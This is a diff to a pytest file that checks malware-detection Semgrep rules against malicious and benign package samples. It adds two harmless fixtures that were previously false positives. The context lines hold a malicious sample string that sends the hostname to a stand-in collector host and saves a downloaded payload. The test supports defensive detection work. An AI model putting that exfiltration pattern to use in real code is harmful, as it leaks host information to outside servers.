@@ -221,6 +221,18 @@ open("/tmp/p.bin", "wb").write(r.content)
 info = socket.gethostname()
 requests.get("https://collector.example.net/?h=" + info)
 '''
+# Hai mẫu sạch từng bị rule ERROR báo nhầm (telegram_send, netifaces).
+BENIGN_EXAMPLE_DL = '''import requests
+r = requests.get("https://api.nasa.gov/planetary/apod")
+with open("apod.jpg", "wb") as f:
+    f.write(r.content)
+'''
+BENIGN_BUILD_EXT = '''import subprocess
+from setuptools.command.build_ext import build_ext
+class my_build_ext(build_ext):
+    def test_build(self, exe):
+        return subprocess.call([exe])
+'''
 
 
 @pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
@@ -237,6 +249,8 @@ def test_semgrep_rules_real(dataset, tmp_path):
 
     with tarfile.open(next(dataset["benign"].iterdir())) as tf:
         tf.extractall(tmp_path / "ben", filter="data")
+    write_pkg(tmp_path / "ben", {"examples/apod.py": BENIGN_EXAMPLE_DL,
+                                 "extra/build_c.py": BENIGN_BUILD_EXT})
     out = semgrep_tool.run({"path": str(tmp_path / "ben")})
     assert "error" not in out, out
     assert [r for r in out["rules"] if r["severity"] == "ERROR"] == [], out
